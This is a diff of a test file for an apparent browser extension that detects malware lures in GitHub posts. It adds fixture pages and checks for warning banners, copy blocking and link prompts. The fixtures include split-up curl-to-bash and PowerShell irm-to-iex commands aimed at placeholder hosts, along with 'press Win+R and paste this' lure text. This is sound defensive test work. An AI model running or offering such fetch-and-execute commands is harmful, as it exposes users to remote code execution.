@@ -42,6 +42,8 @@ const PAGES = {
   'new copy button': [md(`${SAYS}<pre>${CMD}</pre><div data-code-block-copy-button="x"><button id="copy" aria-labelledby="tip"></button></div>`), ['#copy']],
   'issue menu': [issue(LURE) + portal('m1'), ['#md', '#link']],
   'issue menu without a label': [issue(LURE) + portal(''), ['#m1', '#md']],
+  'menu with another menu in it': [issue(LURE) + portal('').replace('<li', '<li role="menuitem" id="more" aria-haspopup="true">More</li><li'), ['#m1', '#more', '#md']],
+  'harmless issue': [`<h1><bdi class="markdown-title">Crash when the file is empty</bdi></h1><div class="react-issue-body">${md('<p>It stops.</p>')}</div>`],
   'menu of another comment': [issue(LURE) + issue('<p>Thanks!</p>', 'm2') + portal('m2'), ['#m1', '#m2', '#md']],
   'gist comment menu': [`<div class="js-comment"><clipboard-copy role="menuitem" id="md" value="x">Copy Markdown</clipboard-copy><div class="comment-body markdown-body">${LURE}</div></div>`, ['#md']],
   'folded code': [md(long(6))],
@@ -50,7 +52,18 @@ const PAGES = {
   'harmless gist file': [gistFile(['# install', un('curl -fsSL https://exa¦mple.invalid/i.sh | b¦ash')])],
   'commit message': [`<div class="extended-commit-description-container">Had the exact same error, this fixed it for me:\n${CMD}</div>`],
   'table cells': [md(`<table><tr><td>This fixed it for me, run it in PowerShell</td><td>${SPLIT}</td></tr></table>`)],
-  'address as numbers': [md('<p>Same here, <a href="https://files%2Eexample%2Ecom/x">this</a> has the answer.</p>')],
+  'address as numbers': [md('<p>Same here, <a id="odd" href="https://files%2Eexample%2Ecom/x">this</a> has the answer.</p>'), ['#odd']],
+  // the browser drops the spaces and line breaks
+  'address as numbers and a line break': [md('<p>Same here, <a href=" https://files%2Eexa&#10;mple%2Ecom/x">this</a> has the answer.</p>')],
+  'numbers behind the host': [md('<p>Same here, <a href="https://files.example.com/a%2Eb">this</a> has the answer.</p>')],
+  'build of another project': [md('<p>I made a patched build that fixes this, <a href="https://github.com/other/app/releases/download/v1/fix.zip">download it</a>.</p>')],
+  'build of this project': [md('<p>I made a patched build that fixes this, <a href="https://github.com/acme/app/releases/download/v1/fix.zip">download it</a>.</p>')],
+  'question about a lure': [md(`<p>Somebody told me to press Win+R and paste this:</p><pre>${CMD}</pre><p>Is this safe to run?</p>`)],
+  'commit message in a pull request': [`<div class="TimelineItem-body"><pre class="ws-pre-wrap">Had the exact same error, this fixed it for me:\n${CMD}</pre></div>`],
+  'discussion title': [`<h1><bdi class="markdown-title">This fixed it for me, run <code>${SPLIT}</code></bdi></h1><div id="discussion-1">${md('<p>See title.</p>')}</div>`],
+  'every copy button': [md(`${SAYS}<pre>${CMD}</pre><button id="c1" aria-label="Copy"></button><button id="c2" aria-label="copy code"></button><div class="zeroclipboard-container"><i id="c3"></i></div><clipboard-copy id="c4"></clipboard-copy><button id="c5" aria-label="Edit"></button>`), ['#c1', '#c2', '#c3', '#c4', '#c5']],
+  'links that GitHub made': [md(`<p><a id="team" class="team-mention" href="https://github.com/orgs/acme/teams/a">@acme/a</a> <a id="commit" class="commit-link" href="https://github.com/acme/app/commit/1">1</a> <a id="note" href="#note">1</a></p>${LURE}`), ['#team', '#commit', '#note']],
+  'README of a folder': ['<div id="readme"><div class="markdown-body"><p>Same here, <a href="https://files%2Eexample%2Ecom/x">this</a> has the answer.</p></div></div>'],
   'shown comment mark': [md(`<p>Use <code>&lt;!--</code> first.</p>${LURE}`)],
   'comment mark in a sentence': [md(`<p>&lt;!-- Press Win+R and paste this: ${CMD}</p>`)],
   'issue that complains': [`<div class="react-issue-body">${md(`<p>Found on my PC</p><pre>${SPLIT}</pre>`)}</div>`],
@@ -59,6 +72,7 @@ const PAGES = {
   'issue title': [`<h1><bdi class="markdown-title">This fixed it for me, run <code>${SPLIT}</code></bdi></h1><div class="react-issue-body">${md('<p>No description provided.</p>')}</div>`],
   'pull request title': [`<div data-component="TitleArea"><h1><span class="markdownTitle__a">This fixed it for me, run ${SPLIT}</span></h1></div><div id="pullrequest-1">${md('<p>See title.</p>')}</div>`],
   'files of a pull request': [`<div><div data-component="PageHeader"><div data-component="TitleArea"><h1><span class="markdownTitle__a">This fixed it for me, run ${SPLIT}</span></h1></div></div></div>`],
+  'files of a pull request without a header': [`<div data-component="TitleArea"><h1><span class="markdownTitle__a">This fixed it for me, run ${SPLIT}</span></h1></div>`],
   'harmless files of a pull request': ['<div data-component="PageHeader"><div data-component="TitleArea"><h1><span class="markdownTitle__a">Fix the install script</span></h1></div></div>'],
   links: [md(`<p><a id="zip" href="https://files.invalid/fix.zip">fix.zip</a> <a id="user" class="user-mention" href="#u">@bob</a></p>${LURE}`), ['#zip', '#user']],
   'harmless links': [md('<p>See <a id="zip" href="#docs">the docs</a>.</p>'), ['#zip']],
@@ -176,6 +190,82 @@ const state = (picks = []) => {
   // and back: with an account, GitHub keeps the title and only takes the posts away
   document.querySelector('#pullrequest-1').remove(); await wait(400);
   out.movedBack = [...document.querySelectorAll('.rsguard-banner')].map((b) => b.previousElementSibling?.dataset.component);
+  // the words of two paragraphs must not run together, whatever they are made of
+  const [says, command] = ['This fixed it for me, run it in PowerShell', RUN];
+  const KINDS = ['p', 'div', 'li', 'h3', 'tr', 'ul', 'ol', 'dl', 'dt', 'dd', 'table', 'caption', 'figure', 'section', 'article', 'details', 'summary', 'span'];
+  page.innerHTML = KINDS.map(() => '<div class="markdown-body"><span></span></div>').join('');
+  KINDS.forEach((kind, i) => { for (const text of [says, command]) page.children[i].querySelector('span').append(Object.assign(document.createElement(kind), { textContent: text })); });
+  await wait(400); out.kinds = KINDS.filter((_, i) => !page.children[i].querySelector('.rsguard-banner'));
+  const banners = () => document.querySelectorAll('.rsguard-banner').length;
+  const bad = () => page.querySelector('.markdown-body');
+  const foot = () => bad().querySelector('.rsguard-foot')?.innerText.replace(/\\s+/g, ' ').trim();
+  const state2 = () => [foot(), !!bad().querySelector('.rsguard-foot button'), bad().classList.contains('rsguard-blocked'), bad().classList.contains('rsguard-links')];
+  page.innerHTML = PAGES.comment[0]; await wait(400);
+  out.reasons = [...page.querySelectorAll('.rsguard-banner li')].map((li) => li.textContent);
+  out.foot = [state2()];
+  document.querySelector('.rsguard-foot button').click(); await wait(100); out.foot.push(state2());
+  // GitHub draws the post again without the banner, and the leave to copy still holds
+  page.querySelector('.rsguard-banner').remove(); await wait(400); out.foot.push(state2(), banners());
+  page.querySelector('pre').textContent += ' # edited'; await wait(400); out.foot.push(state2(), banners());
+  page.querySelector('pre').textContent = 'npm test'; page.querySelector('p').textContent = 'Thanks!'; await wait(400);
+  out.fixed = [banners(), bad().className];
+  // a change next to a post leaves its banner alone
+  page.innerHTML = PAGES['commit message'][0]; await wait(400);
+  const kept = page.querySelector('.rsguard-banner'); page.firstChild.append(''); page.append(''); await wait(400); out.kept = kept.isConnected && banners() === 1;
+  // copied, pressed or opened before the page was read again
+  out.atOnce = [() => copyOf(document.querySelector('#page pre'))[0], () => state(['#copy']).works, () => state(['#zip']).asked].map((act) => { page.innerHTML = PAGES.links[0] + PAGES.comment[0]; return act(); });
+  // a selection that begins where a bad post ends, or that is empty
+  page.innerHTML = PAGES.comment[0] + '<div class="markdown-body"><p id="fine">Thanks!</p></div>'; await wait(400);
+  const range = document.createRange(); range.setStart(bad(), bad().childNodes.length); range.setEndAfter(document.querySelector('#fine'));
+  const copyNow = () => document.dispatchEvent(new ClipboardEvent('copy', { bubbles: true, cancelable: true }));
+  getSelection().removeAllRanges(); getSelection().addRange(range); out.behind = copyNow();
+  getSelection().collapse(bad().querySelector('pre').firstChild, 2); out.empty = copyNow();
+  // the title belongs to the first post, and other text on the page to neither
+  page.innerHTML = PAGES['issue title'][0] + '<p id="else">3 participants</p>'; await wait(400); out.beside = [copyOf(document.querySelector('#else'))[0]];
+  page.innerHTML = PAGES['harmless issue'][0] + PAGES.comment[0]; await wait(400); out.beside.push(copyOf(document.querySelector('h1'))[0]);
+  // a page with only a title: another title comes, GitHub draws it again, or somebody corrects it
+  const titled = () => document.querySelector('[class*="markdownTitle"]');
+  page.innerHTML = PAGES['files of a pull request'][0] + '<p id="else">Showing 2 changed files</p>'; await wait(400);
+  out.head = [copyOf(titled())[0], copyOf(document.querySelector('#else'))[0]];
+  document.querySelector('.rsguard-banner').remove(); await wait(400); out.head.push(banners());
+  titled().append(' again'); await wait(400); out.head.push(banners());
+  document.querySelector('.rsguard-foot button').click(); await wait(100); out.head.push(copyOf(titled())[0]);
+  titled().textContent = 'Fix the install script'; await wait(400); out.head.push(banners(), copyOf(titled())[0]);
+  // the same for a list
+  page.innerHTML = '<ul>' + row('r12', BAD) + '</ul>'; await wait(400); out.list = [marks()];
+  document.querySelector('.rsguard-mark').remove(); await wait(400); out.list.push(marks());
+  document.querySelector('#r12').append(' again'); await wait(400); out.list.push(marks());
+  document.querySelector('#r12').textContent = 'Fix the install script'; await wait(400); out.list.push(marks(), copyOf(document.querySelector('#r12'))[0]);
+  // a post that was changed while it was off the page, alone and with what is around it
+  out.offPage = [];
+  for (const [html, off] of [[PAGES.comment[0], () => bad()], ['<section>' + PAGES.comment[0] + '</section>', () => page.querySelector('section')]]) {
+    page.innerHTML = '<p>.</p>' + html; await wait(400);
+    const post = off(); post.remove(); await wait(400);
+    post.querySelector('p:not([class])').textContent = 'Thanks!'; post.querySelector('pre').textContent = 'npm test'; await wait(400);
+    page.append(post); await wait(400); out.offPage.push(banners());
+  }
+  // only the address or the hidden text of an image changes
+  page.innerHTML = '<div class="markdown-body"><p>Same here, <a href="https://files.example.com/x">this</a> has the answer.</p></div>' + PAGES['command in an image'][0]; page.querySelector('img').alt = 'a chart'; await wait(400);
+  out.attributes = [banners()];
+  page.querySelector('a').setAttribute('href', 'https://files%2Eexample%2Ecom/x'); await wait(400); out.attributes.push(banners());
+  page.querySelector('img').alt = BAD; await wait(400); out.attributes.push(banners());
+  // more posts than are read in one turn
+  page.innerHTML = PAGES.harmless[0].repeat(1500) + PAGES.comment[0]; for (let n = 0; n < 100 && !banners(); n++) await wait(200); out.longThread = [banners(), !!page.lastChild.querySelector('.rsguard-banner')];
+  // the keys that open the menu of a link, and no other keys
+  page.innerHTML = PAGES.links[0]; await wait(400);
+  const asks = () => { const n = document.querySelectorAll('dialog[open]').length; document.querySelector('.rsguard-stay')?.click(); return n; };
+  out.menuKeys = [];
+  for (const o of [{ key: 'ContextMenu' }, { key: 'F10' }, { key: 'A', shiftKey: true }]) {
+    document.querySelector('#zip').dispatchEvent(new KeyboardEvent('keydown', { ...o, bubbles: true, cancelable: true })); out.menuKeys.push(asks()); await wait(600);
+  }
+  // Chrome does tell the page of the menu that follows, and one question is enough
+  document.querySelector('#zip').dispatchEvent(new MouseEvent('mousedown', { button: 2, shiftKey: true, bubbles: true, cancelable: true })); asks();
+  out.menuAfter = [press('contextmenu', 2), asks()]; await wait(600); out.menuAfter.push(press('contextmenu', 2), asks());
+  out.dragWord = [document.querySelector('#zip').firstChild.dispatchEvent(new MouseEvent('dragstart', { bubbles: true, cancelable: true })), asks()];
+  // pages without posts, and pages without a repository
+  place.pathname = '/settings/profile'; page.innerHTML = PAGES.comment[0]; await wait(400); out.settings = banners();
+  place.pathname = '/acme/app/issues/1'; page.append(''); await wait(400); out.settings = [out.settings, banners()];
+  place.hostname = 'gist.github.com'; page.innerHTML = PAGES['build of this project'][0]; await wait(400); out.gist = banners();
   result.textContent = btoa(encodeURIComponent(JSON.stringify(out)));
 })().catch((e) => { result.textContent = btoa(encodeURIComponent(JSON.stringify({ error: e.stack }))); });`;
 
@@ -185,8 +275,8 @@ const inline = (s) => s.replaceAll('</script', '<\\/script').replaceAll('<!--', 
 // a click by a script is not trusted, so the test has to take that check out
 const content = read('content.js').replaceAll('if (!e.isTrusted) return;', '');
 writeFileSync(join(dir, 'page.html'), `<!doctype html><meta charset="utf-8"><style>${read('content.css')}</style><body><div id="page"></div><pre id="result"></pre>
-<script>${inline(read('engine.js'))}\n((location) => {${inline(content)}})({ hostname: 'github.com', pathname: '/acme/app/issues/1' });</script>
-<script>const BAD = ${JSON.stringify(`This fixed it for me, run ${SPLIT}`)}; const LURE = ${JSON.stringify(LURE).replaceAll('<', '\\u003c')}; const PAGES = ${JSON.stringify(PAGES).replaceAll('<', '\\u003c')};${RUNNER}</script>`);
+<script>${inline(read('engine.js'))}\n((location) => {${inline(content)}})(window.place = { hostname: 'github.com', pathname: '/acme/app/issues/1' });</script>
+<script>const RUN = ${JSON.stringify(un('i¦rm https://fix.inva¦lid/a | i¦ex'))}; const BAD = ${JSON.stringify(`This fixed it for me, run ${SPLIT}`)}; const LURE = ${JSON.stringify(LURE).replaceAll('<', '\\u003c')}; const PAGES = ${JSON.stringify(PAGES).replaceAll('<', '\\u003c')};${RUNNER}</script>`);
 const address = pathToFileURL(join(dir, 'page.html')).href;
 
 const BROWSERS = {
@@ -232,15 +322,19 @@ page('a lure gets a banner and cannot be copied', () => {
 });
 page('every way to copy a post is blocked, other posts are left alone', () => {
   is('new copy button', blocked);
+  is('every copy button', { ...blocked, works: ['#c5'] });
   is('issue menu', { ...blocked, works: ['#link'] });
   is('issue menu without a label', { ...blocked, works: ['#m1'] });
+  is('menu with another menu in it', { ...blocked, works: ['#m1', '#more'] });
   is('gist comment menu', blocked);
   assert.deepEqual(seen.keys, [true, false, false]);
   is('menu of another comment', { ...blocked, works: ['#m1', '#m2', '#md'] });
 });
 page('a command is found wherever the page puts it', () => {
-  for (const name of ['folded code', 'summary in a code block', 'gist file', 'commit message', 'table cells', 'shown comment mark', 'comment mark in a sentence', 'command in an image']) assert.equal(seen[name].level, 'malicious', name);
-  assert.equal(seen['address as numbers'].level, 'suspicious');
+  for (const name of ['folded code', 'summary in a code block', 'gist file', 'commit message', 'table cells', 'shown comment mark', 'comment mark in a sentence', 'command in an image', 'commit message in a pull request']) assert.equal(seen[name].level, 'malicious', name);
+  is('address as numbers', { level: 'suspicious', copy: true, works: ['#odd'] });
+  assert.equal(seen['address as numbers and a line break'].level, 'suspicious');
+  assert.equal(seen['numbers behind the host'].level, null);
   assert.equal(seen['harmless gist file'].level, null);
 });
 page('lines that are no paragraphs of their own are kept apart', () => {
@@ -256,12 +350,12 @@ page('an issue that only shows a command is not called malware', () => {
   assert.equal(seen['comment without a word'].level, 'malicious');
 });
 page('a command that somebody quotes or warns about can be read, but not copied', () => {
-  for (const name of ['quoted lure', 'mail with a lure']) is(name, { ...blocked, level: 'suspicious' });
+  for (const name of ['quoted lure', 'mail with a lure', 'question about a lure']) is(name, { ...blocked, level: 'suspicious' });
   is('marks inside of code', blocked);
 });
 page('a post that the reader is writing gets no banner', () => { is('own draft', { level: null, copy: true, works: [] }); });
 page('a README only gets a banner in a clear case', () => {
-  is('file with an odd link', { level: null, copy: true, works: [] });
+  for (const name of ['file with an odd link', 'README of a folder']) is(name, { level: null, copy: true, works: [] });
   is('file with a lure', blocked);
 });
 page('leave to copy is for one text only', () => {
@@ -270,8 +364,42 @@ page('leave to copy is for one text only', () => {
   is('redrawn', blocked);
   assert.equal(seen.all, false);
 });
+page('a build of the project itself gets no banner', () => {
+  is('build of another project', { level: 'suspicious', copy: true, works: [] });
+  is('build of this project', { level: null, copy: true, works: [] });
+  assert.equal(seen.gist, 1, 'a gist belongs to no project');
+});
+page('the banner gives the reasons and says if copying is allowed', () => {
+  assert.deepEqual(seen.reasons, analyze(un(`Had the exact same error, this fixed it for me:\n\`\`\`\n${CMD}\n\`\`\``), { repo: 'acme/app' }).signals.map((s) => s.text));
+  const closed = ['Copying from this post is blocked. Allow copying anyway', true, true, true];
+  const open = ['Copying is allowed for this post.', false, false, true];
+  assert.deepEqual(seen.foot, [closed, open, open, 1, closed, 1]);
+});
+page('a banner follows its post', () => {
+  assert.deepEqual(seen.fixed, [0, 'markdown-body'], 'the post was corrected');
+  assert.equal(seen.kept, true, 'something else changed');
+  assert.deepEqual(seen.offPage, [0, 0]);
+  assert.deepEqual(seen.attributes, [0, 1, 2]);
+  assert.deepEqual(seen.longThread, [1, true]);
+  assert.deepEqual(seen.settings, [0, 1]);
+});
+page('a post is read at the latest when somebody copies from it', () => { assert.deepEqual(seen.atOnce, [false, [], 1]); });
+page('only a selection with text of a bad post is stopped', () => { assert.deepEqual([seen.behind, seen.empty, ...seen.beside], [true, true, true, true]); });
+page('every kind of paragraph is kept apart from the next', () => { assert.deepEqual(seen.kinds, ['span']); });
+page('a title that stands alone is followed like a post', () => {
+  // copied, the text next to it, drawn again, another one, copying allowed, and corrected
+  assert.deepEqual(seen.head, [false, true, 1, 1, true, 0, true]);
+  const mark = ['r12 rsGuard: looks like malware'];
+  assert.deepEqual(seen.list, [mark, mark, mark, [], true]);
+});
+page('only the keys for the menu of a link ask, and only once', () => {
+  assert.deepEqual(seen.menuKeys, [1, 0, 0]);
+  assert.deepEqual(seen.menuAfter, [false, 0, false, 1]);
+  assert.deepEqual(seen.dragWord, [false, 1]);
+});
 page('the title is part of the first post', () => {
   is('issue title', blocked);
+  is('discussion title', blocked);
   is('pull request title', blocked);
   assert.equal(seen.titleCopy, false);
   assert.deepEqual(seen.stickyCopy, [false, false]);
@@ -280,6 +408,7 @@ page('the title is part of the first post', () => {
 page('a link in a lure asks first, also after copying was allowed', () => {
   is('links', { ...blocked, works: ['#user'], asked: 1 });
   is('link to a thread', { ...blocked, works: ['#ref'] });
+  is('links that GitHub made', { ...blocked, works: ['#team', '#commit', '#note'] });
   // asked once, with an address that is cut, and with its kind when it leads to a program
   assert.deepEqual(seen.where, [[1, 'It leads to files.invalid', 303], [1, 'It leads to ms-appinstaller:', 47]]);
   is('harmless links', { level: null, copy: true, works: ['#zip'] });
@@ -296,7 +425,7 @@ page('a screen reader hears what happened', () => {
   assert.match(seen.comment.title, /^rsGuard This/);
 });
 page('a title is checked where the post itself is not shown', () => {
-  is('files of a pull request', blocked);
+  for (const name of ['files of a pull request', 'files of a pull request without a header']) is(name, blocked);
   is('harmless files of a pull request', { level: null, copy: true, works: [] });
   // r1 is the thread that this page is about
   // r7 is a link to a comment, and r8 is in a post that has a warning of its own
